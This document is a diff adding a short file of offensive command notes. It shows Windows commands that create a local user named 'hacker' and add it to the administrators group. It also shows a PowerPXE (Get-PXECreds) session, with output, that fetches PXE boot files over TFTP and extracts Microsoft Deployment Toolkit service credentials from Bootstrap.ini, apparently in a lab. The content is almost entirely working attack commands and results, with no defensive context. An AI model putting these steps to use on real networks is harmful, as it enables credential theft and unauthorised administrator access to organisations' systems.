@@ -1,0 +1,22 @@
+net user hacker Password123! /add
+net localgroup administrators /add hacker
+PS > Import-Module .\PowerPXE.ps1
+PS > Get-PXEcreds -InterfaceAlias Ethernet
+PS > Get-PXECreds -InterfaceAlias « lab 0 »
+>> Get a valid IP address
+>>> >>> DHCP proposal IP address: 192.168.22.101
+>>> >>> DHCP Validation: DHCPACK
+>>> >>> IP address configured: 192.168.22.101
+>> Request BCD File path
+>>> >>> BCD File path:  \Tmp\x86x64{5AF4E332-C90A-4015-9BA2-F8A7C9FF04E6}.bcd
+>>> >>> TFTP IP Address:  192.168.22.3
+>> Launch TFTP download
+>>>> Transfer succeeded.
+>> Parse the BCD file: conf.bcd
+>>>> Identify wim file : \Boot\x86\Images\LiteTouchPE_x86.wim
+>>>> Identify wim file : \Boot\x64\Images\LiteTouchPE_x64.wim
+>> Open LiteTouchPE_x86.wim
+>>>> Finding Bootstrap.ini
+>>>> >>>> DeployRoot = \\LAB-MDT\DeploymentShare$
+>>>> >>>> UserID = MdtService
+>>>> >>>> UserPassword = Somepass1
